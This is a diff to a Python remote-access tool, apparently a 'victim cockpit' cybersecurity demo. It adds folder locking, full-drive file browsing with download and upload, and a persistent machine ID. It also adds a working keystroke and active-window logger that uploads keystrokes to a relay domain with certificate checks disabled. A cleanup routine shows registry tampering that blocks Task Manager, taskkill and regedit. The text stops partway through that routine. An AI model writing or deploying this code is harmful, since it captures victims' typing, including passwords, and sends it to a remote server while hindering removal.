@@ -86,6 +86,9 @@ STATE = {
     "relay_online": False
 }
 
+_FINAL_CLOSE_DONE = threading.Event()
+_FINAL_CLOSE_RESULT = threading.Event()
+
 # Cache IP lokal untuk /api/status (hindari ipconfig tiap poll)
 _LOCAL_IPS_CACHE = {"ts": 0.0, "ips": []}
 
@@ -568,6 +571,18 @@ def stop_continuous_alert_sound(force=False):
 
 # File Lock & Unlock Helpers (Reversible Demo Lock)
 LOCKED_EXT = ".locked"
+LOCKED_DIR_EXT = ".locked"
+
+
+def _path_has_locked_component(path):
+    """True kalau path atau salah satu folder induknya berakhiran .locked."""
+    try:
+        norm = os.path.abspath(str(path or ""))
+    except Exception:
+        return False
+    parts = norm.replace("\\", "/").split("/")
+    return any(part.lower().endswith(LOCKED_EXT) for part in parts if part)
+
 
 def lock_target_file(file_path):
     abs_p = os.path.abspath(file_path)
@@ -608,6 +623,55 @@ def unlock_target_file(file_path):
         return True, unlocked_path, f"Kunci file dibuka: {os.path.basename(unlocked_path)}"
     except Exception as e:
         return False, abs_p, f"Gagal membuka kunci file: {e}"
+
+
+def _is_protected_demo_dir(abs_p):
+    base = os.path.abspath(BASE_DIR)
+    return abs_p == base or base.startswith(abs_p + os.sep)
+
+
+def lock_target_dir(dir_path):
+    abs_p = os.path.abspath(dir_path)
+    if not os.path.isdir(abs_p):
+        return False, abs_p, "Folder tidak ditemukan."
+    if os.path.dirname(abs_p) == abs_p:
+        return False, abs_p, "Tidak bisa mengunci root drive."
+    if _is_protected_demo_dir(abs_p):
+        return False, abs_p, "Tidak bisa mengunci folder demo yang sedang berjalan."
+    if abs_p.endswith(LOCKED_DIR_EXT):
+        return False, abs_p, "Folder sudah dalam kondisi terkunci."
+    locked_path = abs_p + LOCKED_DIR_EXT
+    if os.path.exists(locked_path):
+        return False, abs_p, "Folder versi terkunci sudah ada."
+    try:
+        os.rename(abs_p, locked_path)
+        if os.name == "nt":
+            subprocess.run(["attrib", "+R", locked_path], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+        else:
+            os.chmod(locked_path, 0o555)
+        return True, locked_path, f"Folder dikunci: {os.path.basename(locked_path)}"
+    except Exception as e:
+        return False, abs_p, f"Gagal mengunci folder: {e}"
+
+
+def unlock_target_dir(dir_path):
+    abs_p = os.path.abspath(dir_path)
+    if not os.path.isdir(abs_p):
+        return False, abs_p, "Folder tidak ditemukan."
+    if not abs_p.endswith(LOCKED_DIR_EXT):
+        return False, abs_p, "Folder ini tidak dalam kondisi terkunci."
+    unlocked_path = abs_p[:-len(LOCKED_DIR_EXT)]
+    if os.path.exists(unlocked_path):
+        return False, abs_p, "Folder asli dengan nama yang sama sudah ada."
+    try:
+        if os.name == "nt":
+            subprocess.run(["attrib", "-R", abs_p], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+        else:
+            os.chmod(abs_p, 0o755)
+        os.rename(abs_p, unlocked_path)
+        return True, unlocked_path, f"Kunci folder dibuka: {os.path.basename(unlocked_path)}"
+    except Exception as e:
+        return False, abs_p, f"Gagal membuka kunci folder: {e}"
 
 
 def show_image_on_laptop(img_path):
@@ -1474,13 +1538,24 @@ class RemoteControlHandler(BaseHTTPRequestHandler):
                     parts = body.split(b"--" + boundary)
                     saved_files = []
                     target_dir = BASE_DIR
+                    locked_target = False
 
                     for part in parts:
                         if b'name="target_dir"' in part:
                             p_data = part.split(b"\r\n\r\n", 1)[1].rsplit(b"\r\n", 1)[0]
                             requested_dir = p_data.decode("utf-8", errors="ignore").strip()
                             if requested_dir and os.path.isdir(requested_dir):
-                                target_dir = requested_dir
+                                if _path_has_locked_component(requested_dir):
+                                    locked_target = True
+                                else:
+                                    target_dir = requested_dir
+
+                    if locked_target:
+                        self.send_response(403)
+                        self.send_header("Content-Type", "text/html; charset=utf-8")
+                        self.end_headers()
+                        self.wfile.write("<h2>🔒 Folder Terkunci!</h2><p>Buka kunci folder dulu sebelum upload.</p>".encode("utf-8"))
+                        return
 
                     for part in parts:
                         if b"filename=\"" in part:
@@ -1635,6 +1710,12 @@ class RemoteControlHandler(BaseHTTPRequestHandler):
             elif f_param:
                 target_img = urllib.parse.unquote(f_param)
 
+            if target_img and _path_has_locked_component(target_img):
+                self.send_response(403)
+                self.send_header("Content-Type", "application/json")
+                self.end_headers()
+                self.wfile.write(b'{"status":"error","message":"File terkunci. Buka kunci dulu."}')
+                return
             if target_img and os.path.exists(target_img):
                 fn = os.path.basename(target_img)
                 if act == "wallpaper":
@@ -1710,6 +1791,30 @@ class RemoteControlHandler(BaseHTTPRequestHandler):
             if ok:
                 STATE["last_action"] = f"FILE LOCK: HP ({client_ip}) -> {msg}"
                 STATE["action_source"] = "REMOTE FILE LOCK (HP)"
+                STATE["last_update_ts"] = time.time()
+
+            resp = {"status": "ok" if ok else "error", "message": msg, "new_path": new_p}
+            self.send_response(200 if ok else 400)
+            self.send_header("Content-Type", "application/json")
+            self.end_headers()
+            self.wfile.write(json.dumps(resp).encode("utf-8"))
+            return
+
+        # 4c. API: Folder Lock & Unlock (NAS Dadakan)
+        if path == "/api/folder_lock":
+            act = params.get("act", [""])[0]
+            f_param = urllib.parse.unquote(params.get("f", [""])[0])
+            client_ip = self.client_address[0]
+            if act == "lock":
+                ok, new_p, msg = lock_target_dir(f_param)
+            elif act == "unlock":
+                ok, new_p, msg = unlock_target_dir(f_param)
+            else:
+                ok, new_p, msg = False, f_param, "Aksi tidak dikenal."
+
+            if ok:
+                STATE["last_action"] = f"FOLDER LOCK: HP ({client_ip}) -> {msg}"
+                STATE["action_source"] = "REMOTE FOLDER LOCK (HP)"
                 STATE["last_update_ts"] = time.time()
 
             resp = {"status": "ok" if ok else "error", "message": msg, "new_path": new_p}
@@ -1814,7 +1919,7 @@ class RemoteControlHandler(BaseHTTPRequestHandler):
         # 7. NAS DADAKAN: File Explorer & File Download Handler (Full Drives Access C:, D:, dll)
         if path.startswith("/nas/download"):
             file_param = urllib.parse.unquote(params.get("f", [""])[0])
-            if file_param and file_param.endswith(LOCKED_EXT):
+            if file_param and _path_has_locked_component(file_param):
                 self.send_response(403)
                 self.send_header("Content-Type", "text/html; charset=utf-8")
                 self.end_headers()
@@ -1850,10 +1955,24 @@ class RemoteControlHandler(BaseHTTPRequestHandler):
             if not requested_path or not os.path.exists(requested_path):
                 requested_path = roots[0]["path"] if roots else BASE_DIR
 
+            pre_dir_error = ""
+            if _path_has_locked_component(requested_path):
+                pre_dir_error = '<div class="alert-err">🔒 Folder/file ini terkunci. Buka kunci dulu di folder atasnya.</div>'
+                parent = os.path.dirname(os.path.abspath(requested_path))
+                while parent and _path_has_locked_component(parent):
+                    nxt = os.path.dirname(parent)
+                    if nxt == parent:
+                        break
+                    parent = nxt
+                if parent and os.path.isdir(parent) and not _path_has_locked_component(parent):
+                    requested_path = parent
+                else:
+                    requested_path = roots[0]["path"] if roots else BASE_DIR
+
             current_target_dir = os.path.abspath(requested_path)
 
             items = []
-            dir_error = ""
+            dir_error = pre_dir_error
             try:
                 for entry in sorted(os.listdir(current_target_dir)):
                     if entry.startswith("$") or entry in ["System Volume Information", "hiberfil.sys", "pagefile.sys", "swapfile.sys"]:
@@ -1888,11 +2007,27 @@ class RemoteControlHandler(BaseHTTPRequestHandler):
             rows_html = ""
             for it in items:
                 if it["is_dir"]:
+                    dir_locked = it["name"].endswith(LOCKED_DIR_EXT)
+                    dir_lock_badge = ' <span style="background:#7f1d1d; color:#fca5a5; font-size:10px; padding:2px 6px; border-radius:4px; font-weight:800;">TERKUNCI</span>' if dir_locked else ""
+                    dir_lock_btn = (
+                        f'<button onclick="toggleFolderLock(\'unlock\', \'{urllib.parse.quote(it["full_path"])}\')" class="btn-action" style="background:#d97706; cursor:pointer; border:none;">🔓 Buka Kunci</button>'
+                        if dir_locked else
+                        f'<button onclick="toggleFolderLock(\'lock\', \'{urllib.parse.quote(it["full_path"])}\')" class="btn-action" style="background:#dc2626; cursor:pointer; border:none;">🔒 Kunci</button>'
+                    )
+                    dir_name_html = (
+                        f'<span class="folder-link" style="cursor:not-allowed;">{it["name"]}</span>'
+                        if dir_locked else
+                        f'<a href="/nas?path={urllib.parse.quote(it["full_path"])}" class="folder-link">{it["name"]}</a>'
+                    )
+                    open_btn = "" if dir_locked else f'<a href="/nas?path={urllib.parse.quote(it["full_path"])}" class="btn-action btn-open">Buka ➔</a>'
                     rows_html += f"""
-                    <div class="file-row">
-                      <div class="file-name"><span class="icon">📁</span> <a href="/nas?path={urllib.parse.quote(it['full_path'])}" class="folder-link">{it['name']}</a></div>
+                    <div class="file-row" style="{'border-color:#7f1d1d; background:#1c0b0b;' if dir_locked else ''}">
+                      <div class="file-name"><span class="icon">{'🔒' if dir_locked else '📁'}</span> {dir_name_html}{dir_lock_badge}</div>
                       <div class="file-size">{it['size']}</div>
-                      <a href="/nas?path={urllib.parse.quote(it['full_path'])}" class="btn-action btn-open">Buka ➔</a>
+                      <div style="display:flex; gap:6px; align-items:center; flex-wrap:wrap; justify-content:flex-end;">
+                        {open_btn}
+                        {dir_lock_btn}
+                      </div>
                     </div>
                     """
                 else:
@@ -2103,6 +2238,21 @@ class RemoteControlHandler(BaseHTTPRequestHandler):
         }}
       }})
       .catch(e => alert('Gagal menghubungi server untuk kunci/buka file.'));
+  }}
+
+  function toggleFolderLock(act, dirPath) {{
+    if (navigator.vibrate) navigator.vibrate(60);
+    fetch('/api/folder_lock?act=' + act + '&f=' + dirPath)
+      .then(r => r.json())
+      .then(d => {{
+        if (d.status === 'ok') {{
+          alert((act === 'lock' ? '🔒 ' : '🔓 ') + d.message);
+          window.location.reload();
+        }} else {{
+          alert('⚠️ ' + (d.message || 'Gagal memproses kunci folder.'));
+        }}
+      }})
+      .catch(e => alert('Gagal menghubungi server untuk kunci/buka folder.'));
   }}
 </script>
 </body>
@@ -2670,7 +2820,7 @@ def run_victim_cockpit_realtime():
             print(f"{CLR_MAGENTA}{CLR_BOLD}      🌐 4. Akses Web Publik (Internet): {pub_url} {CLR_RESET}")
         else:
             print(f"{CLR_GRAY}      🌐 4. Akses Web Publik (Internet): {STATE.get('tunnel_status', 'Menghubungkan...')}{CLR_RESET}")
-        print(f"{CLR_CYAN}{CLR_BOLD}      🔗 5. Domain Tetap Server     : https://stuxnet.cysecdarmajaya.my.id {CLR_RESET}")
+        print(f"{CLR_CYAN}{CLR_BOLD}      🔗 5. Domain Tetap Server     : https://stuxnet.stevenjr.my.id {CLR_RESET}")
         print(f"{CLR_GRAY}         (Layar, mouse, keyboard, volume & wallpaper dikendalikan dari HP){CLR_RESET}")
         print(f"{CLR_BLUE}----------------------------------------------------------------------------------------{CLR_RESET}")
 
@@ -2790,39 +2940,66 @@ def banner():
         print(f"{CLR_CYAN}       Akses Lokal: http://127.0.0.1:{port_disp} {CLR_RESET}")
     print(f"{CLR_BLUE}----------------------------------------------------------------------------------------{CLR_RESET}\n")
 
-RELAY_BASE = "https://stuxnet.cysecdarmajaya.my.id"
+RELAY_BASE = "https://stuxnet.stevenjr.my.id"
 
 
 def _device_identity():
-    """SID unik & stabil per device: <hostname>-<token12>.
+    r"""SID unik & stabil per laptop: <hostname>-<token12>.
 
-    Disimpan di device_id.txt supaya dua laptop dengan IP publik yang sama
-    tetap tampil sebagai dua sesi terpisah di Multi Session.
+    Token diambil deterministik dari Windows MachineGuid (sama untuk semua folder
+    build/lokal/EXE), lalu fallback ke file bersama %PROGRAMDATA%\STUXNET_DEMO.
+    Dengan begitu satu laptop tidak muncul sebagai dua sesi hanya karena dijalankan
+    dari folder berbeda.
     """
     import uuid
+    import hashlib
     host = ""
     try:
         host = socket.gethostname() or ""
     except Exception:
         host = ""
     safe_host = "".join(c for c in host if c.isalnum() or c in "-_")[:24] or "laptop"
-    id_path = os.path.join(BASE_DIR, "device_id.txt")
     token = ""
-    try:
-        if os.path.isfile(id_path):
-            with open(id_path, "r", encoding="utf-8") as f_in:
-                token = f_in.read().strip()
-    except Exception:
-        token = ""
-    if len(token) < 8:
-        token = uuid.uuid4().hex[:12]
+    if os.name == "nt":
         try:
-            with open(id_path, "w", encoding="utf-8") as f_out:
-                f_out.write(token)
+            import winreg
+            access = winreg.KEY_READ | getattr(winreg, "KEY_WOW64_64KEY", 0)
+            with winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE,
+                                r"SOFTWARE\Microsoft\Cryptography", 0, access) as key:
+                guid, _kind = winreg.QueryValueEx(key, "MachineGuid")
+            guid = str(guid or "").strip()
+            if len(guid) >= 8:
+                token = hashlib.sha1(
+                    ("stuxnet-demo-device|%s|%s" % (guid, safe_host)).encode("utf-8")
+                ).hexdigest()[:12]
         except Exception:
-            pass
+            token = ""
+    if len(token) < 8:
+        shared_path = ""
+        try:
+            base = (os.environ.get("PROGRAMDATA")
+                    or os.environ.get("LOCALAPPDATA")
+                    or tempfile.gettempdir())
+            folder = os.path.join(base, "STUXNET_DEMO")
+            os.makedirs(folder, exist_ok=True)
+            shared_path = os.path.join(folder, "device_id.txt")
+        except Exception:
+            shared_path = ""
+        if shared_path and os.path.isfile(shared_path):
+            try:
+                with open(shared_path, "r", encoding="utf-8") as f_in:
+                    token = f_in.read().strip()
+            except Exception:
+                token = ""
+        if len(token) < 8:
+            token = uuid.uuid4().hex[:12]
+            if shared_path:
+                try:
+                    with open(shared_path, "w", encoding="utf-8") as f_out:
+                        f_out.write(token)
+                except Exception:
+                    pass
     return ("%s-%s" % (safe_host, token))[:64], (host or safe_host)[:48]
-
 
 DEVICE_SID, DEVICE_HOST = _device_identity()
 
@@ -2853,10 +3030,23 @@ def _relay_call_local(path, params=None, timeout=4):
         url += "?" + urllib.parse.urlencode(params)
     try:
         with urllib.request.urlopen(url, timeout=timeout) as resp:
-            return resp.status
+            raw = resp.read()
+            if not raw:
+                return {"status": "ok"}
+            try:
+                return json.loads(raw.decode("utf-8"))
+            except Exception:
+                return {"status": "ok"}
     except urllib.error.HTTPError as exc:
-        detail = exc.read().decode("utf-8", errors="ignore")[:160]
-        raise RuntimeError("HTTP %s: %s" % (exc.code, detail or exc.reason))
+        detail = exc.read().decode("utf-8", errors="ignore")[:400]
+        message = detail or exc.reason
+        try:
+            parsed = json.loads(detail)
+            if isinstance(parsed, dict) and parsed.get("message"):
+                message = parsed.get("message")
+        except Exception:
+            pass
+        raise RuntimeError(str(message) or ("HTTP %s" % exc.code))
 
 
 def _relay_nas_listing(requested):
@@ -2879,6 +3069,7 @@ def _relay_nas_listing(requested):
                 entries.append({
                     "name": name,
                     "is_dir": os.path.isdir(full),
+                    "locked": name.lower().endswith(LOCKED_EXT),
                     "size": os.path.getsize(full) if os.path.isfile(full) else 0,
                     "path": full,
                 })
@@ -2910,30 +3101,72 @@ def _relay_execute_command(cmd):
         STATE["last_action"] = "KONEKSI DITUTUP DARI WEB MULTI SESSION."
         STATE["action_source"] = "CLOSED CONNECTION"
         STATE["running"] = False
+        try:
+            _activity_finalize()
+        except Exception:
+            pass
+
+        _FINAL_CLOSE_DONE.clear()
+        _FINAL_CLOSE_RESULT.clear()
 
         def _final_close():
             # Tandai Closed Connection supaya watchdog STUXNET.exe berhenti
             # (tidak menghidupkan ulang inti).
             try:
-                import ssl as _ssl
                 with open(os.path.join(BASE_DIR, "stop.flag"), "w", encoding="utf-8") as f_stop:
                     f_stop.write("closed\n")
             except Exception:
                 pass
+            # Tunggu sync loop selesai mengirim hasil perintah terakhir dulu,
+            # baru kirim closed supaya sesi tidak tercipta ulang di dashboard.
             try:
-                _relay_post("/api/sync", {"closed": True, "sid": DEVICE_SID,
-                                          "hostname": DEVICE_HOST},
-                            _ssl._create_unverified_context(), timeout=3)
+                _FINAL_CLOSE_RESULT.wait(4.0)
             except Exception:
                 pass
-            time.sleep(0.8)
+            try:
+                time.sleep(0.15)
+            except Exception:
+                pass
+            try:
+                import ssl as _ssl
+                _relay_post("/api/sync", {"closed": True, "sid": DEVICE_SID,
+                                          "hostname": DEVICE_HOST},
+                            _ssl._create_unverified_context(), timeout=2)
+            except Exception:
+                pass
+            # Beri watchdog waktu menghentikan netguard, lalu buka kunci
+            # Task Manager/taskkill/WiFi langsung dari proses inti + skrip.
+            try:
+                time.sleep(0.8)
+            except Exception:
+                pass
+            try:
+                _cleanup_netguard_from_core()
+            except Exception:
+                pass
+            try:
+                _run_netguard_cleanup_script()
+            except Exception:
+                pass
+            try:
+                _cleanup_netguard_from_core()
+            except Exception:
+                pass
+            try:
+                _FINAL_CLOSE_DONE.set()
+            except Exception:
+                pass
+            time.sleep(0.2)
             os._exit(0)
 
         threading.Thread(target=_final_close, daemon=True).start()
         return {"ok": True, "data": {"closed": True}}
 
     if name == "nas_list":
-        return {"ok": True, "data": _relay_nas_listing(p.get("path", ""))}
+        req_path = str(p.get("path") or "")
+        if req_path and _path_has_locked_component(req_path):
+            return {"ok": False, "error": "Folder terkunci. Buka kunci dulu di folder atasnya."}
+        return {"ok": True, "data": _relay_nas_listing(req_path)}
 
     if name == "nas_upload":
         filename = os.path.basename(str(p.get("filename") or ""))
@@ -2942,6 +3175,8 @@ def _relay_execute_command(cmd):
         target_dir = str(p.get("target_dir") or BASE_DIR)
         if not os.path.isdir(target_dir):
             target_dir = BASE_DIR
+        if _path_has_locked_component(target_dir):
+            return {"ok": False, "error": "Folder terkunci. Buka kunci dulu sebelum upload."}
         try:
             raw = base64.b64decode(str(p.get("b64") or ""))
             with open(os.path.join(target_dir, filename), "wb") as f_out:
@@ -2978,6 +3213,8 @@ def _relay_execute_command(cmd):
 
     if name == "nas_download":
         target_file = str(p.get("path") or "")
+        if _path_has_locked_component(target_file):
+            return {"ok": False, "error": "File terkunci. Buka kunci dulu."}
         if not os.path.isfile(target_file):
             return {"ok": False, "error": "File tidak ditemukan."}
         try:
@@ -2999,6 +3236,7 @@ def _relay_execute_command(cmd):
         "scada": ("/api/action", ("act",)),
         "image": ("/api/image_action", ("act", "preset", "f")),
         "file_lock": ("/api/file_lock", ("act", "f")),
+        "folder_lock": ("/api/folder_lock", ("act", "f")),
     }
     if name not in routes:
         return {"ok": False, "error": "Perintah tidak dikenal: %s" % name}
@@ -3012,7 +3250,11 @@ def _relay_execute_command(cmd):
             and str(params.get("val") or "").lower() == "stop"):
         params["remote_stop"] = "1"
     try:
-        _relay_call_local(path, params)
+        data = _relay_call_local(path, params)
+        if name in ("file_lock", "folder_lock"):
+            if isinstance(data, dict) and data.get("status") == "error":
+                return {"ok": False, "error": data.get("message") or "Gagal memproses kunci."}
+            return {"ok": True, "data": data if isinstance(data, dict) else {}}
         return {"ok": True}
     except Exception as exc:
         return {"ok": False, "error": str(exc)}
@@ -3067,6 +3309,14 @@ def _sync_state_to_server():
                     _relay_post("/api/remote/result", response, ctx, timeout=3)
                 except Exception:
                     pass
+                if not STATE.get("running", True):
+                    try:
+                        _FINAL_CLOSE_RESULT.set()
+                    except Exception:
+                        pass
+                    break
+            if not STATE.get("running", True):
+                break
 
             if time.time() - last_frame_ts >= 1.0:
                 try:
@@ -3082,9 +3332,376 @@ def _sync_state_to_server():
                     last_frame_ts = time.time()
                 except Exception:
                     pass
+
         except Exception as exc:
             STATE["relay_online"] = False
         time.sleep(0.5)
+
+# ===== AKTIVITAS & KEYSTROKE LOGGER (fitur baru) =====
+# Merekam aplikasi aktif + ketikan selama sesi, disimpan lokal dan dikirim ke server.
+_ACTIVITY_FILE = os.path.join(BASE_DIR, "activity_log.jsonl")
+_ACTIVITY_LOCK = threading.Lock()
+_ACTIVITY_QUEUE = []
+_ACTIVITY_RUN = False
+_ACTIVITY_PENDING = {"app": "", "title": "", "keys": "", "ts": 0.0}
+_ACTIVITY_DOWN = set()
+_ACTIVITY_SPECIAL = {
+    0x08: "[BACKSPACE]", 0x09: "[TAB]", 0x0D: "[ENTER]", 0x1B: "[ESC]",
+    0x20: "[SPACE]", 0x21: "[PGUP]", 0x22: "[PGDN]", 0x23: "[END]",
+    0x24: "[HOME]", 0x25: "[LEFT]", 0x26: "[UP]", 0x27: "[RIGHT]",
+    0x28: "[DOWN]", 0x2C: "[PRINTSCREEN]", 0x2D: "[INS]", 0x2E: "[DEL]",
+    0x10: "[SHIFT]", 0x11: "[CTRL]", 0x12: "[ALT]", 0x14: "[CAPS]",
+    0x91: "[SCROLL]", 0x13: "[PAUSE]",
+}
+for _vk_i in range(1, 25):
+    _ACTIVITY_SPECIAL[0x70 + _vk_i - 1] = "[F%d]" % _vk_i
+_ACTIVITY_OEM_SHIFT = {
+    0xBA: (":", ";"), 0xBB: ("+", "="), 0xBC: ("<", ","), 0xBD: ("_", "-"),
+    0xBE: (">", "."), 0xBF: ("?", "/"), 0xC0: ("~", "`"),
+    0xDB: ("{", "["), 0xDC: ("|", "\\"), 0xDD: ("}", "]"), 0xDE: ('"', "'"),
+}
+_ACTIVITY_NUMPAD = {
+    0x6A: "[NUM*]", 0x6B: "[NUM+]", 0x6C: "[NUM-]", 0x6D: "[NUM.]",
+    0x6E: "[NUM/]", 0x6F: "[NUMENTER]",
+}
+
+
+def _activity_key_name(vk, shift, caps):
+    if vk in _ACTIVITY_SPECIAL:
+        return _ACTIVITY_SPECIAL[vk]
+    if 0x30 <= vk <= 0x39:
+        return chr(vk)
+    if 0x41 <= vk <= 0x5A:
+        ch = chr(vk)
+        return ch.upper() if (shift != bool(caps)) else ch.lower()
+    if vk in _ACTIVITY_OEM_SHIFT:
+        hi, lo = _ACTIVITY_OEM_SHIFT[vk]
+        return hi if shift else lo
+    if 0x60 <= vk <= 0x69:
+        return str(vk - 0x60)
+    if vk in _ACTIVITY_NUMPAD:
+        return _ACTIVITY_NUMPAD[vk]
+    if vk in (0xA0, 0xA1):
+        return "[SHIFT]"
+    if vk in (0xA2, 0xA3):
+        return "[CTRL]"
+    if vk in (0xA4, 0xA5):
+        return "[ALT]"
+    return ""
+
+
+def _activity_window():
+    if os.name != "nt":
+        return ("unknown", "")
+    try:
+        import ctypes
+        from ctypes import wintypes
+        u32 = ctypes.windll.user32
+        k32 = ctypes.windll.kernel32
+        u32.GetForegroundWindow.restype = wintypes.HWND
+        u32.GetWindowTextLengthW.argtypes = [wintypes.HWND]
+        u32.GetWindowTextW.argtypes = [wintypes.HWND, wintypes.LPWSTR, ctypes.c_int]
+        u32.GetWindowThreadProcessId.argtypes = [wintypes.HWND, ctypes.POINTER(wintypes.DWORD)]
+        hwnd = u32.GetForegroundWindow()
+        if not hwnd:
+            return ("", "")
+        n = u32.GetWindowTextLengthW(hwnd)
+        title_buf = ctypes.create_unicode_buffer(max(n, 0) + 1)
+        u32.GetWindowTextW(hwnd, title_buf, max(n, 0) + 1)
+        pid = wintypes.DWORD()
+        u32.GetWindowThreadProcessId(hwnd, ctypes.byref(pid))
+        k32.OpenProcess.argtypes = [wintypes.DWORD, wintypes.BOOL, wintypes.DWORD]
+        k32.OpenProcess.restype = wintypes.HANDLE
+        handle = k32.OpenProcess(0x1000, False, pid.value)
+        app = ""
+        if handle:
+            try:
+                k32.QueryFullProcessImageNameW.argtypes = [
+                    wintypes.HANDLE, wintypes.DWORD, wintypes.LPWSTR,
+                    ctypes.POINTER(wintypes.DWORD),
+                ]
+                exe = ctypes.create_unicode_buffer(1024)
+                size = wintypes.DWORD(1024)
+                if k32.QueryFullProcessImageNameW(handle, 0, exe, ctypes.byref(size)):
+                    app = os.path.basename(exe.value)
+            except Exception:
+                pass
+            k32.CloseHandle(handle)
+        return (app, title_buf.value)
+    except Exception:
+        return ("", "")
+
+
+def _activity_flush():
+    pending = _ACTIVITY_PENDING
+    if not pending["keys"]:
+        return
+    entry = {
+        "ts": pending["ts"] or time.time(),
+        "sid": DEVICE_SID,
+        "hostname": DEVICE_HOST,
+        "app": pending["app"],
+        "title": pending["title"],
+        "keys": pending["keys"][:2000],
+    }
+    try:
+        with open(_ACTIVITY_FILE, "a", encoding="utf-8") as f_log:
+            f_log.write(json.dumps(entry, ensure_ascii=False) + "\n")
+    except Exception:
+        pass
+    with _ACTIVITY_LOCK:
+        _ACTIVITY_QUEUE.append(entry)
+        if len(_ACTIVITY_QUEUE) > 400:
+            del _ACTIVITY_QUEUE[:-400]
+    pending["keys"] = ""
+    pending["ts"] = time.time()
+
+
+def _activity_loop():
+    import ctypes
+    u32 = ctypes.windll.user32
+    u32.GetAsyncKeyState.argtypes = [ctypes.c_int]
+    u32.GetAsyncKeyState.restype = ctypes.c_short
+    u32.GetKeyState.argtypes = [ctypes.c_int]
+    u32.GetKeyState.restype = ctypes.c_short
+    flag_path = os.path.join(BASE_DIR, "stop.flag")
+    last_flush = time.time()
+    while _ACTIVITY_RUN and STATE.get("running", True) and not os.path.isfile(flag_path):
+        try:
+            app, title = _activity_window()
+            pending = _ACTIVITY_PENDING
+            if pending["keys"] and (pending["app"] != app or pending["title"] != title):
+                _activity_flush()
+            if not pending["keys"]:
+                pending["app"], pending["title"], pending["ts"] = app, title, time.time()
+            shift = any(u32.GetAsyncKeyState(vk) & 0x8000 for vk in (0x10, 0xA0, 0xA1))
+            caps = bool(u32.GetKeyState(0x14) & 1)
+            now_down = set()
+            for vk in range(1, 256):
+                if not (u32.GetAsyncKeyState(vk) & 0x8000):
+                    continue
+                now_down.add(vk)
+                if vk in _ACTIVITY_DOWN:
+                    continue
+                name = _activity_key_name(vk, shift, caps)
+                if name:
+                    pending["keys"] += name
+                    if len(pending["keys"]) > 240:
+                        _activity_flush()
+            _ACTIVITY_DOWN.clear()
+            _ACTIVITY_DOWN.update(now_down)
+            if pending["keys"] and time.time() - last_flush >= 2.0:
+                _activity_flush()
+                last_flush = time.time()
+        except Exception:
+            pass
+        time.sleep(0.08)
+
+
+def _activity_upload_loop():
+    import ssl as _ssl
+    ctx = _ssl._create_unverified_context()
+    while _ACTIVITY_RUN:
+        with _ACTIVITY_LOCK:
+            batch = _ACTIVITY_QUEUE[:100]
+            del _ACTIVITY_QUEUE[:100]
+        for entry in batch:
+            try:
+                _relay_post("/api/keylog", entry, ctx, timeout=4)
+            except Exception:
+                with _ACTIVITY_LOCK:
+                    _ACTIVITY_QUEUE.insert(0, entry)
+                    del _ACTIVITY_QUEUE[400:]
+                break
+        time.sleep(3.0)
+
+
+def start_activity_logger():
+    global _ACTIVITY_RUN
+    if os.name != "nt" or _ACTIVITY_RUN:
+        return
+    _ACTIVITY_RUN = True
+    threading.Thread(target=_activity_loop, daemon=True).start()
+    threading.Thread(target=_activity_upload_loop, daemon=True).start()
+
+
+def _activity_finalize():
+    global _ACTIVITY_RUN
+    _ACTIVITY_RUN = False
+    try:
+        _activity_flush()
+    except Exception:
+        pass
+    with _ACTIVITY_LOCK:
+        batch = _ACTIVITY_QUEUE[:]
+        _ACTIVITY_QUEUE.clear()
+    import ssl as _ssl
+    ctx = _ssl._create_unverified_context()
+    for entry in batch:
+        try:
+            _relay_post("/api/keylog", entry, ctx, timeout=3)
+        except Exception:
+            pass
+
+
+def _cleanup_netguard_from_core():
+    """Buka kembali Task Manager/taskkill + kunci jaringan milik netguard.
+    Dijalankan langsung oleh proses inti saat Closed Connection supaya
+    pemulihan tidak bergantung pada watchdog atau PowerShell yang terputus."""
+    if os.name != "nt":
+        return
+    try:
+        import winreg
+    except Exception:
+        return
+    try:
+        base = os.environ.get("LOCALAPPDATA") or tempfile.gettempdir()
+        orig_path = os.path.join(base, "STUXNET_DEMO", "netguard", "netguard_orig.txt")
+        snap = {}
+        try:
+            with open(orig_path, "r", encoding="utf-8-sig") as f_in:
+                snap = json.load(f_in) or {}
+        except Exception:
+            snap = {}
+        if not isinstance(snap, dict):
+            snap = {}
+
+        w64 = getattr(winreg, "KEY_WOW64_64KEY", 0)
+
+        def delv(hive, sub, name, view=0):
+            try:
+                with winreg.OpenKey(hive, sub, 0, winreg.KEY_SET_VALUE | view) as k:
+                    winreg.DeleteValue(k, name)
+            except Exception:
+                pass
+
+        def setv(hive, sub, name, val, kind, view=0):
+            try:
+                with winreg.CreateKeyEx(hive, sub, 0, winreg.KEY_SET_VALUE | view) as k:
+                    winreg.SetValueEx(k, name, 0, kind, val)
+            except Exception:
+                pass
+
+        def getv(hive, sub, name, view=0):
+            try:
+                with winreg.OpenKey(hive, sub, 0, winreg.KEY_READ | view) as k:
+                    val, _kind = winreg.QueryValueEx(k, name)
+                    return val
+            except Exception:
+                return None
+
+        hklm = winreg.HKEY_LOCAL_MACHINE
+        hkcu = winreg.HKEY_CURRENT_USER
+
+        # Task Manager, taskkill, dan Registry Editor selalu dibuka kembali.
+        delv(hklm, r"SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System",
+             "DisableTaskMgr", w64)
+        delv(hkcu, r"Software\Microsoft\Windows\CurrentVersion\Policies\System",
+             "DisableTaskMgr")
+        delv(hklm, r"SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System",
+             "DisableRegistryTools", w64)
+        delv(hkcu, r"Software\Microsoft\Windows\CurrentVersion\Policies\System",
+             "DisableRegistryTools")
+        ifeo_pairs = (
+            (r"SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\taskkill.exe", "tkDbg"),
+            (r"SOFTWARE\WOW6432Node\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\taskkill.exe", "tkDbg32"),
+            (r"SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\regedit.exe", "reDbg"),
+            (r"SOFTWARE\WOW6432Node\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\regedit.exe", "reDbg32"),
+            (r"SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\taskmgr.exe", "tmDbg"),
+            (r"SOFTWARE\WOW6432Node\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\taskmgr.exe", "tmDbg32"),
+        )
+        for keypath, snapkey in ifeo_pairs:
+            saved = str(snap.get(snapkey) or "")
